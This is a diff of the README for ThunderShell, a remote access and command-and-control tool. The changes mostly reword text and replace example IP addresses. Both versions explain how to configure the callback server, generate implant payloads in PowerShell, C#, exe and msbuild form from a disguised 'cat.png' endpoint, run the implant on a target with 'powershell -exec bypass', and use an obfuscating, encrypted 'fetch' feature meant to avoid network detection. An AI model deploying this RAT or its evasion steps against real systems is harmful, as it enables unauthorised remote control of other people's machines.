@@ -18,40 +18,40 @@ Oneliner that will fetch ThunderShell and install it.
 git clone https://github.com/Mr-Un1k0d3r/ThunderShell; cd ThunderShell; python3 ThunderShell.py default.json
 ```
 
-ThunderShell will automatically download and install the needed packages upon the first initiation but if you are curious about what it install here is the list:
+ThunderShell will automatically download and install the needed packages upon the first initiation. If you are curious about what is being install here is the list:
 ```
-apt install redis-server 
 apt install mono-mcs 
-apt install python3-tabulate 
-apt install python3-redis 
-apt install python3-flask 
 apt install python3-dev 
-apt install python3-pip 
 apt install python3-gevent 
+apt install python3-flask 
+apt install python3-pip 
+apt install python3-redis 
+apt install python3-tabulate 
+apt install redis-server 
 python3 -m pip install flask-socketio
 ```
 
 ## 2. Configuration
-First, the configuration file needs to be configured properly. Here is an example of a configuration file `default.json`:
+You will need to substitute the IP address in `default.json` with the IP address of your server.
 
 ```
 {
     "aliases": {
         "myalias": ""
     },
-    "callback-url": "http://192.168.197.131:8080",
+    "callback-url": "http://192.168.1.5:8080",
     "cli-sync-delay": 5,
     "debug-mode": "off",
     "encryption-key": "PppEWCIgXbsepIwnuRIHtQLC",
     "gui-font-family": "\"Trebuchet MS\", Helvetica, sans-serif",
     "gui-font-size": "0.35cm",
-    "gui-host": "192.168.197.131",
+    "gui-host": "192.168.1.5",
     "gui-https-cert-path": "cert.pem",
     "gui-https-enabled": "off",
     "gui-port": "13337",
     "http-default-404": "default.html",
     "http-download-path": "cat.png",
-    "http-host": "192.168.197.131",
+    "http-host": "192.168.1.5",
     "http-port": 8080,
     "http-profile": "profile.json",
     "http-server": "Microsoft-IIS/7.5",
@@ -77,10 +77,10 @@ First, the configuration file needs to be configured properly. Here is an exampl
 
 The `server-password` and `encryption-key` are generated automatically after the first successful initiation.
 
-### HTTPS Configuration for both the Web UI and the C2
+### HTTPS configuration for the web GUI and C2
 
-If `https-enabled` is `on`, `https-cert-path` must point to a PEM file with this structure:
-If `gui-https-enabled` is `on`, `gui-https-cert-path` must point to a PEM file with this structure:
+If `https-enabled` is `on`, `https-cert-path` must point to a PEM file with the structure below:
+If `gui-https-enabled` is `on`, `gui-https-cert-path` must point to a PEM file with the structure below:
 ```
 -----BEGIN RSA PRIVATE KEY-----
 ... (private key in base64 encoding) ...
@@ -95,10 +95,10 @@ If `gui-https-enabled` is `on`, `gui-https-cert-path` must point to a PEM file w
 The server, including the web interface, are started from the CLI:
 
 ```
-$ python3 ThunderShell.py default.json MrUn1k0d3r
+python3 ThunderShell.py default.json MrUn1k0d3r
 ```
 
-`default.json` is the configuration file. `MrUn1k0d3r` is the username for the session. By default the HTTP daemon and Web GUI will be launched. It can also be started without the httpd daemon and the web ui using the following switch `-nohttpd` and `-nogui` .
+`default.json` is the configuration file. `MrUn1k0d3r` is the username for the session. By default, the HTTP daemon and web GUI will be launched. It can also be started without the httpd daemon and the web GUI using the following switch `-nohttpd` and `-nogui` .
 
 ## 4. Using ThunderShell
 
@@ -107,57 +107,59 @@ $ python3 ThunderShell.py default.json MrUn1k0d3r
 Currently ThunderShell supports:
 
 * `C#` as `cs`
-* `powershell` as `ps`
 * `C# exe` as `exe`
 * `msbuild` as `msbuild`
+* `powershell` as `ps`
 
-Note that the default option is powershell `ps`
+Note that the default option is powershell or `ps`
 
 ThunderShell generates payloads through the web interface. The endpoint is defined by the `http-download-path` variable.
-Based on the configuration file, to generate a payload simply browse to:
+To generate a payload simply browse to:
 ```
-http://192.168.0.3:8080/cat.png
+http://192.168.1.5:8080/cat.png
 ```
 
-The endpoint supports several options that can be fetch using the following URL `http://192.168.0.3:8443/cat.png/<type>/<delay>/`
+The endpoint supports several options that can be fetched using the following URL: `http://192.168.1.5:8443/cat.png/<type>/<delay>/`
 
-`<type>` supports `msbuild`, `cs`, `ps` and `exe` for now. `<delay>` is the amount of sleep (in milliseconds) between each callback. Its default value is `10000` (10 seconds).
+`<type>` supports `msbuild`, `cs`, `ps` and `exe`. 
+`<delay>` is the amount of sleep in milliseconds between each callback. Its default value is `10000` (10 seconds).
 
-The endpoint is also responsible of setting the callback URL based on the `callback-url` defined in the configuration. You can have a proxy in front of your server that have a different URL.
+The endpoint is also responsible of setting the callback URL based on the `callback-url` defined in the configuration. 
+You can have a proxy in front of your server that has a different URL.
 
 ### Getting a shell
 
 There are several way of executing the RAT on the target. One simple example is to use powershell:
 
 ```
-http://192.168.0.3:8080/cat.png/ps/
+http://192.168.1.5:8080/cat.png/ps/
 ```
 
-Once the file is saved. Execute it using the following command
+Once the file has been downloaded, execute it using the following command:
 
 ```
 powershell -exec bypass import-module .\file.ps1
 ```
 
-The executable can be downloaded directly
+The executable can be downloaded directly.
 
 ```
-http://192.168.0.3:8080/cat.png/exe/
+http://192.168.1.5:8080/cat.png/exe/
 ```
 
-The raw C# data can be downloaded and modified manually
+The raw C# data can be downloaded and modified manually.
 ```
-http://192.168.0.3:8080/cat.png/cs/
+http://192.168.1.5:8080/cat.png/cs/
 ```
 
 ### Using the CLI
-The example below executes Windows and Powershell commmands directly without invoking `powershell.exe`. The `fetch` command is used to obfuscate the powershell script. The server will download the data from the link specified, then encrypt it using the RC4 key and send it to the client. The client will then perform decryption and execute the code avoiding network detection.
+The example below executes Windows and PowerShell commmands directly without invoking `powershell.exe`. The `fetch` command is used to obfuscate the PowerShell script. The server will download the data from the link specified, encrypt it using an RC4 key then send it to the client. The client will then perform decryption and execute the code, while avoiding network detection.
 
 ```
 python3 ThunderShell.py default.json MrUn1k0d3r
 
 
-             .#"    =[ Thunder Shell 2.0.1 | RingZer0 Team ]=
+             .#"    =[ ThunderShell 3.1.2 | RingZer0 Team ]=
            .##"
         .###"       __       __    _________    __            __
        ###P        ###|     ###|  ##########|  ###|          ###|
@@ -174,7 +176,7 @@ python3 ThunderShell.py default.json MrUn1k0d3r
 [*] Generating new keys
 [+] Current Active session UUID is c8ab130e-9ec1-40d5-a5de-cb7c0ec9698a
 
-[+] Starting web server on 192.168.17.129 port 8080
+[+] Starting web server on 192.168.1.5 port 8080
 
 (Main)>>> help
 
